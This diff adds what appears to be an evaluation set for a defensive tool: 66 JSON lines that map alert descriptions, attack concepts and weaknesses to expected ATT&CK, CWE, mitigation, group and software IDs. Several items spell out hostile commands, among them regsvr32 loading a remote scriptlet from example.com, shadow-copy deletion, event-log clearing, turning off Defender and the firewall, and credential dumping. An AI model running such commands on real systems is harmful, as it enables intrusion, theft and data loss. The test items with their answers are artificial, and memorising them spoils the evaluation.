@@ -1,0 +1,66 @@
+{"qid": "Q01", "type": "alert", "question": "powershell.exe started with -EncodedCommand followed by a long base64 string", "expected": ["T1059.001", "T1086"]}
+{"qid": "Q02", "type": "alert", "question": "rundll32.exe loads comsvcs.dll and calls MiniDump on a process", "expected": ["T1003.001"]}
+{"qid": "Q03", "type": "alert", "question": "a scheduled task is created with schtasks /create to run a script every minute", "expected": ["T1053.005"]}
+{"qid": "Q04", "type": "alert", "question": "a new Windows service is installed whose binary sits in a temp folder", "expected": ["T1031", "T1050", "T1543.003"]}
+{"qid": "Q05", "type": "alert", "question": "reg.exe adds a value under HKCU Software Microsoft Windows CurrentVersion Run", "expected": ["T1060", "T1547.001"]}
+{"qid": "Q06", "type": "alert", "question": "vssadmin delete shadows /all /quiet is executed", "expected": ["T1490"]}
+{"qid": "Q07", "type": "alert", "question": "wevtutil cl security is run to clear the Windows event log", "expected": ["T1070.001", "T1685.005"]}
+{"qid": "Q08", "type": "alert", "question": "mshta.exe executes a remote HTA file from a URL", "expected": ["T1170", "T1218.005"]}
+{"qid": "Q09", "type": "alert", "question": "regsvr32 /s /u /i:http://example.com/file.sct scrobj.dll", "expected": ["T1117", "T1218.010"]}
+{"qid": "Q10", "type": "alert", "question": "certutil -urlcache -split -f is used to download an executable", "expected": ["T1105"]}
+{"qid": "Q11", "type": "alert", "question": "wmic /node process call create runs a command on a remote host", "expected": ["T1047"]}
+{"qid": "Q12", "type": "alert", "question": "PSEXESVC service created on a remote host and a command executed through it", "expected": ["T1021.002", "T1035", "T1077", "T1569.002"]}
+{"qid": "Q13", "type": "alert", "question": "net user /add creates a new local account", "expected": ["T1136.001"]}
+{"qid": "Q14", "type": "alert", "question": "CreateRemoteThread used to inject code into explorer.exe", "expected": ["T1055"]}
+{"qid": "Q15", "type": "alert", "question": "Set-MpPreference -DisableRealtimeMonitoring $true turns off Windows Defender", "expected": ["T1054", "T1089", "T1562", "T1562.001", "T1562.006", "T1685"]}
+{"qid": "Q16", "type": "alert", "question": "bitsadmin /transfer downloads a file in the background", "expected": ["T1197"]}
+{"qid": "Q17", "type": "alert", "question": "Microsoft Word spawns cmd.exe after a user opened an attachment", "expected": ["T1193", "T1204.002", "T1566.001"]}
+{"qid": "Q18", "type": "alert", "question": "a non-system process opens lsass.exe with PROCESS_VM_READ access", "expected": ["T1003.001"]}
+{"qid": "Q19", "type": "alert", "question": "ntdsutil creates an IFM snapshot containing ntds.dit", "expected": ["T1003.003"]}
+{"qid": "Q20", "type": "alert", "question": "net group \"domain admins\" /domain lists members of the domain admin group", "expected": ["T1069.002"]}
+{"qid": "Q21", "type": "alert", "question": "nltest /domain_trusts lists the trust relationships of the domain", "expected": ["T1482"]}
+{"qid": "Q22", "type": "alert", "question": "one workstation scans many hosts on port 445", "expected": ["T1046"]}
+{"qid": "Q23", "type": "alert", "question": "an interactive RDP session from a workstation to a server using mstsc", "expected": ["T1021.001", "T1076"]}
+{"qid": "Q24", "type": "alert", "question": "a malicious DLL placed next to a signed executable is loaded instead of the real one", "expected": ["T1038", "T1574.001", "T1574.002"]}
+{"qid": "Q25", "type": "alert", "question": "file timestamps are modified to match older system files", "expected": ["T1070.006", "T1099"]}
+{"qid": "Q26", "type": "alert", "question": "registry value UseLogonCredential under WDigest is set to 1", "expected": ["T1112"]}
+{"qid": "Q27", "type": "alert", "question": "PowerShell uses Invoke-Expression with DownloadString to run a payload in memory", "expected": ["T1059.001", "T1086", "T1105"]}
+{"qid": "Q28", "type": "alert", "question": "files are compressed into a password protected archive with rar a -hp before upload", "expected": ["T1560.001"]}
+{"qid": "Q29", "type": "alert", "question": "many Kerberos service ticket requests using RC4 encryption for service accounts", "expected": ["T1208", "T1558.003"]}
+{"qid": "Q30", "type": "alert", "question": "many files are encrypted and a ransom note appears in every folder", "expected": ["T1486"]}
+{"qid": "Q31", "type": "alert", "question": "reg save is used to copy the SAM and SYSTEM registry hives", "expected": ["T1003.002"]}
+{"qid": "Q32", "type": "alert", "question": "a non-domain-controller asks a domain controller for directory replication", "expected": ["T1003.006"]}
+{"qid": "Q33", "type": "alert", "question": "a WMI event subscription is created to run a command at logon", "expected": ["T1084", "T1546.003"]}
+{"qid": "Q34", "type": "alert", "question": "the AppInit_DLLs registry value is modified", "expected": ["T1103", "T1546.010"]}
+{"qid": "Q35", "type": "alert", "question": "fodhelper.exe is launched after a registry key it reads was changed to bypass UAC", "expected": ["T1088", "T1548.002"]}
+{"qid": "Q36", "type": "alert", "question": "netsh advfirewall set allprofiles state off disables the firewall", "expected": ["T1562.004", "T1686"]}
+{"qid": "Q37", "type": "alert", "question": "very long random subdomain DNS queries sent to a single external domain", "expected": ["T1048", "T1071.004"]}
+{"qid": "Q38", "type": "alert", "question": "pass the hash: logon with an NTLM hash instead of a password", "expected": ["T1075", "T1550.002"]}
+{"qid": "Q39", "type": "concept", "question": "What is OS credential dumping?", "expected": ["T1003"]}
+{"qid": "Q40", "type": "concept", "question": "phishing emails with a malicious attachment", "expected": ["T1193", "T1566.001"]}
+{"qid": "Q41", "type": "concept", "question": "an adversary logs in with stolen valid accounts", "expected": ["T1078"]}
+{"qid": "Q42", "type": "concept", "question": "abuse of trusted system binaries to proxy the execution of malicious code", "expected": ["T1218"]}
+{"qid": "Q43", "type": "concept", "question": "ransomware encrypts data to interrupt availability", "expected": ["T1486"]}
+{"qid": "Q44", "type": "concept", "question": "lateral movement through SMB and Windows admin shares", "expected": ["T1021.002", "T1077"]}
+{"qid": "Q45", "type": "concept", "question": "an attacker deletes the command history to hide what they ran", "expected": ["T1070.003", "T1146"]}
+{"qid": "Q46", "type": "concept", "question": "a malicious file is named like a legitimate system binary", "expected": ["T1036", "T1036.005"]}
+{"qid": "Q47", "type": "cwe", "question": "user input is concatenated into a SQL query", "expected": ["CWE-89"]}
+{"qid": "Q48", "type": "cwe", "question": "user input is reflected in a web page without escaping, so a script runs in the browser", "expected": ["CWE-79"]}
+{"qid": "Q49", "type": "cwe", "question": "writing data past the end of a buffer", "expected": ["CWE-787"]}
+{"qid": "Q50", "type": "cwe", "question": "memory is used after it has been freed", "expected": ["CWE-416"]}
+{"qid": "Q51", "type": "cwe", "question": "../ sequences in a file name let a user read files outside the intended folder", "expected": ["CWE-22"]}
+{"qid": "Q52", "type": "cwe", "question": "a password is hard-coded in the source code", "expected": ["CWE-798"]}
+{"qid": "Q53", "type": "cwe", "question": "user-controlled input is passed to a system shell command", "expected": ["CWE-78"]}
+{"qid": "Q54", "type": "cwe", "question": "the server fetches a URL supplied by the user and returns the result", "expected": ["CWE-918"]}
+{"qid": "Q55", "type": "relation", "question": "Which mitigation helps protect credentials stored in LSASS memory?", "expected": ["M1017", "M1025", "M1026", "M1027", "M1028", "M1040", "M1043"], "kind": "mitigation", "anchor": "T1003.001"}
+{"qid": "Q56", "type": "relation", "question": "Which mitigation helps recover from data encryption by ransomware?", "expected": ["M1040", "M1053"], "kind": "mitigation", "anchor": "T1486"}
+{"qid": "Q57", "type": "relation", "question": "Which mitigation limits abuse of PowerShell?", "expected": ["M1026", "M1038", "M1042", "M1045", "M1049"], "kind": "mitigation", "anchor": "T1059.001"}
+{"qid": "Q58", "type": "relation", "question": "How can phishing attachments be mitigated?", "expected": ["M1017", "M1018", "M1021", "M1031", "M1047", "M1049", "M1054"], "kind": "mitigation", "anchor": "T1566.001"}
+{"qid": "Q59", "type": "relation", "question": "Which mitigation reduces the risk of UAC bypass?", "expected": ["M1026", "M1047", "M1051", "M1052"], "kind": "mitigation", "anchor": "T1548.002"}
+{"qid": "Q60", "type": "relation", "question": "Which threat groups dump credentials from LSASS memory?", "expected": ["G0003", "G0004", "G0006", "G0007", "G0022", "G0027", "G0034", "G0037", "G0049", "G0050", "G0059", "G0060", "G0061", "G0064", "G0065", "G0068", "G0069", "G0077", "G0087", "G0091", "G0093", "G0094", "G0096", "G0102", "G0107", "G0108", "G0117", "G0119", "G0125", "G0129", "G0143", "G1003", "G1006", "G1016", "G1017", "G1023", "G1030", "G1036", "G1039", "G1040", "G1048", "G1051", "G1054", "G1055"], "kind": "group", "anchor": "T1003.001"}
+{"qid": "Q61", "type": "relation", "question": "Which threat groups encrypt data for impact (ransomware)?", "expected": ["G0034", "G0046", "G0059", "G0061", "G0082", "G0092", "G0096", "G0119", "G1015", "G1024", "G1032", "G1036", "G1043", "G1046", "G1050", "G1051", "G1053", "G1055", "G1056", "G1058"], "kind": "group", "anchor": "T1486"}
+{"qid": "Q62", "type": "relation", "question": "Which threat groups use PowerShell for execution?", "expected": ["G0007", "G0009", "G0010", "G0016", "G0021", "G0022", "G0027", "G0032", "G0033", "G0034", "G0035", "G0037", "G0038", "G0040", "G0045", "G0046", "G0047", "G0049", "G0050", "G0051", "G0052", "G0059", "G0060", "G0061", "G0062", "G0064", "G0065", "G0069", "G0073", "G0076", "G0078", "G0079", "G0080", "G0082", "G0084", "G0087", "G0090", "G0091", "G0092", "G0093", "G0094", "G0096", "G0099", "G0100", "G0102", "G0105", "G0108", "G0114", "G0115", "G0117", "G0119", "G0121", "G0125", "G0129", "G0131", "G0133", "G0139", "G0140", "G0142", "G0143", "G1001", "G1003", "G1006", "G1012", "G1015", "G1016", "G1017", "G1018", "G1019", "G1021", "G1022", "G1023", "G1024", "G1031", "G1034", "G1035", "G1039", "G1040", "G1043", "G1044", "G1046", "G1048", "G1051", "G1053", "G1055", "G1059"], "kind": "group", "anchor": "T1059.001"}
+{"qid": "Q63", "type": "relation", "question": "Which malware or tools are used to dump LSASS memory?", "expected": ["S0002", "S0005", "S0046", "S0056", "S0121", "S0154", "S0187", "S0192", "S0194", "S0342", "S0349", "S0357", "S0363", "S0365", "S0367", "S0368", "S0378", "S0428", "S0439", "S0583", "S0606", "S0633", "S0681", "S0692", "S1060", "S1242"], "kind": "software", "anchor": "T1003.001"}
+{"qid": "Q64", "type": "relation", "question": "Which malware or tools perform process injection?", "expected": ["S0024", "S0032", "S0040", "S0044", "S0084", "S0093", "S0154", "S0168", "S0176", "S0198", "S0201", "S0206", "S0226", "S0240", "S0247", "S0260", "S0266", "S0331", "S0332", "S0347", "S0348", "S0363", "S0376", "S0378", "S0380", "S0398", "S0436", "S0438", "S0446", "S0469", "S0470", "S0473", "S0496", "S0533", "S0534", "S0554", "S0561", "S0579", "S0581", "S0596", "S0614", "S0633", "S0650", "S0660", "S0664", "S0670", "S0681", "S0692", "S0695", "S1039", "S1050", "S1059", "S1065", "S1074", "S1081", "S1100", "S1105", "S1122", "S1159", "S1181", "S9019", "S9020", "S9021", "S9023", "S9025", "S9050"], "kind": "software", "anchor": "T1055"}
+{"qid": "Q65", "type": "relation", "question": "Which Sigma rules detect scheduled task creation?", "expected": ["T1053.005"], "kind": "rule", "anchor": "T1053.005", "hit_type": "sigma_rule"}
+{"qid": "Q66", "type": "relation", "question": "Which detection rules look for clearing of Windows event logs?", "expected": ["T1070.001", "T1685.005"], "kind": "rule", "anchor": "T1685.005", "hit_type": "sigma_rule"}
